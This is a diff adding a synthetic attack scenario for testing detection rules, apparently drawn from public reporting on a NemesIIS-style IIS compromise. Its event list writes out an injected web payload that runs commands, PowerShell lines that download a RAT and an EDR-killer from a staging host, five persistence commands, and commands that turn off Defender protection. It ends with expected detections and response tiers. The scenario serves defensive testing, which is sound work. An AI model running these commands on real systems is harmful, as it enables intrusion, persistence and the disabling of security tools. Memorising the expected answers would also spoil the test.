@@ -1,0 +1,82 @@
+# Synthetic scenario built from public reporting (Acronis TRU: v8agent.exe saved as C:\ProgramData\winsvc.exe with five
+# persistence entries; EDR-killer delivered as a side-load zip) after a NemesIIS-style foothold with a hex sentinel.
+id: atk07_rat_persistence_edrkiller
+kind: attack
+title: Post-exploitation RAT under ProgramData with five persistence entries, EDR-killer side-load + unsigned driver
+provenance:
+  - 'public: Acronis TRU NemesIIS follow-on reporting (v8agent.exe -> C:\ProgramData\winsvc.exe, 5 persistence entries, EDR-killer side-load zip)'
+  - 'public: Talos NemesIIS reporting (random hex sentinels around command output)'
+seed: 707
+domain: corp.example.org
+assets:
+  - {host: web06, ip: 192.0.2.15, site: events.example.org, class: C, role: iis, os: WindowsServer2019}
+actors:
+  agent: 203.0.113.70
+  stage: 198.51.100.88
+  c2: 203.0.113.150
+events:
+  - t: 0
+    type: web_request
+    src: agent
+    method: GET
+    uri: '/:”,1) #If P=0 End Sub Shared Sub New HttpContext.Current.Response.Headers(“X-Marker”)=“${hex:8}” End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.${build}_none_x/default.aspx/'
+    step: '${sp}'
+    query: x
+    status: '${st}'
+    ua: 'Go-http-client/1.1'
+    repeat: 10
+    every: 1.3
+    jitter: 0.4
+    vary:
+      build: ['15713.0', '15744.0', '15920.100', '15552.0', '15000.0', '15100.0', '15200.0', '15300.0', '15400.0', '15806.0']
+      st: [404, 404, 404, 404, 404, 404, 404, 404, 404, 200]
+      sp: [FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, FINGERPRINT, VERIFY]
+  - {t: 14, type: web_request, src: agent, method: GET, uri: '/:”,1) #If P=0 End Sub Shared Sub New Dim o=CreateObject(“WScript.Shell”).Exec(“cmd.exe /c echo 5f1c9a2e & whoami & echo 5f1c9a2e”) End Sub Sub R(__ctrl) #EndIf /.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_x/default.aspx/', query: x, status: 200, ua: 'Go-http-client/1.1', bytes: 433, step: VERIFY}
+  - {dt: 0.1, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c echo 5f1c9a2e & whoami & echo 5f1c9a2e', step: VERIFY}
+  - {dt: 0.05, type: process_create, image: whoami.exe, parent_image: cmd.exe, cmdline: whoami}
+  # RAT download to ProgramData
+  - {dt: 3, type: process_create, image: powershell.exe, parent_image: w3wp.exe, cmdline: 'powershell.exe -nop -w hidden -c "iwr http://198.51.100.88/v8agent.exe -OutFile C:\ProgramData\winsvc.exe; echo 5f1c9a2e"', step: DOWNLOAD}
+  - {dt: 0.3, type: network_conn, image: powershell.exe, dst: stage, dst_port: 80, bytes_in: 2310144}
+  - {dt: 2, type: file_create, image: powershell.exe, path: 'C:\ProgramData\winsvc.exe', size: 2310144}
+  # five persistence entries
+  - {dt: 2, type: process_create, image: schtasks.exe, parent_image: w3wp.exe, cmdline: 'schtasks /create /tn "WinSvcUpdate" /tr C:\ProgramData\winsvc.exe /sc onstart /ru SYSTEM /f', step: PERSIST}
+  - {dt: 1.5, type: process_create, image: sc.exe, parent_image: w3wp.exe, cmdline: 'sc create WinSvcHost binPath= C:\ProgramData\winsvc.exe start= auto', step: PERSIST}
+  - {dt: 0.4, type: service_install, name: WinSvcHost, path: 'C:\ProgramData\winsvc.exe', step: PERSIST}
+  - {dt: 1.5, type: process_create, image: reg.exe, parent_image: w3wp.exe, cmdline: 'reg add HKLM\Software\Microsoft\Windows\CurrentVersion\Run /v winsvc /t REG_SZ /d C:\ProgramData\winsvc.exe /f', step: PERSIST}
+  - {dt: 1.5, type: process_create, image: reg.exe, parent_image: w3wp.exe, cmdline: 'reg add "HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon" /v Userinit /t REG_SZ /d "C:\Windows\system32\userinit.exe,C:\ProgramData\winsvc.exe" /f', step: PERSIST}
+  - {dt: 1.5, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c copy C:\ProgramData\winsvc.exe "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\winsvc.exe"', step: PERSIST}
+  - {dt: 0.1, type: file_create, image: cmd.exe, path: 'C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\winsvc.exe', size: 2310144}
+  # EDR killer: side-load zip, unsigned driver from ProgramData, AV tamper
+  - {dt: 4, type: process_create, image: powershell.exe, parent_image: w3wp.exe, cmdline: 'powershell.exe -nop -w hidden -c "iwr http://198.51.100.88/upd.zip -OutFile C:\ProgramData\upd.zip; Expand-Archive C:\ProgramData\upd.zip C:\ProgramData\upd -Force"', step: DOWNLOAD}
+  - {dt: 0.3, type: network_conn, image: powershell.exe, dst: stage, dst_port: 80, bytes_in: 880640}
+  - {dt: 1, type: file_create, image: powershell.exe, path: 'C:\ProgramData\upd.zip', size: 880640}
+  - {dt: 0.5, type: file_create, image: powershell.exe, path: 'C:\ProgramData\upd\VendorUpdate.exe', size: 412160}
+  - {dt: 0.01, type: file_create, image: powershell.exe, path: 'C:\ProgramData\upd\version.dll', size: 98304}
+  - {dt: 0.01, type: file_create, image: powershell.exe, path: 'C:\ProgramData\upd\kdrv.sys', size: 35840}
+  - {dt: 1, type: process_create, image: 'C:\ProgramData\upd\VendorUpdate.exe', parent_image: w3wp.exe, cmdline: 'C:\ProgramData\upd\VendorUpdate.exe', step: IMPAIR}
+  - {dt: 0.8, type: driver_load, path: 'C:\ProgramData\upd\kdrv.sys', signed: false, step: IMPAIR}
+  - {dt: 1, type: process_create, image: powershell.exe, parent_image: w3wp.exe, cmdline: 'powershell.exe -nop -c "Set-MpPreference -DisableRealtimeMonitoring $true -DisableIOAVProtection $true"', step: IMPAIR}
+  # the RAT starts as a service and beacons
+  - {dt: 5, type: process_create, image: 'C:\ProgramData\winsvc.exe', parent_image: services.exe, user: 'NT AUTHORITY\SYSTEM', cmdline: 'C:\ProgramData\winsvc.exe'}
+  - {dt: 1, type: network_conn, image: winsvc.exe, dst: c2, dst_port: 443, bytes_out: 2100, bytes_in: 1300}
+expected:
+  aia:
+    - {id: AIA-SEQ, confidence: High, via: [edr], strict: true}
+    - {id: AIA-01, confidence: Medium, via: [edr]}
+    - {id: AIA-02, confidence: Medium, via: [edr]}
+    - {id: AIA-05, confidence: High, via: [web]}
+    - {id: AIA-06, confidence: Medium, via: [edr]}
+    - {id: AIA-07, confidence: Medium, via: [web]}
+    - {id: AIA-13, confidence: Booster, via: [web]}
+  accepted:
+    - {detector: 'emu:fortiedr', id: AIA-01, reason: '2026-12-13: FortiEDR queries have no regex (Lucene wildcards only); the random-hex sentinel form of the AIA-01 marker (echo <hex> & ... & echo <hex>) is not expressible (fortinet/fortiedr/README.md section 7). The same line is still a VERIFY step through AIA-02v (it runs whoami), so the sequence is unaffected.'}
+  tempo_booster: true
+  score_band: likely
+  top_confidence: High
+  target_class: C
+  response:
+    A: 'auto: block IP (no expiry, human release), kill process, quarantine file; page now; isolation human-approved (<15 min)'
+    B: 'auto: block IP, kill process tree, quarantine file, recycle app pool; isolation one-click'
+    C: 'auto-isolate + block IP + collect investigation package'
+    D: 'auto-isolate + block IP'
+    E: 'auto-isolate'
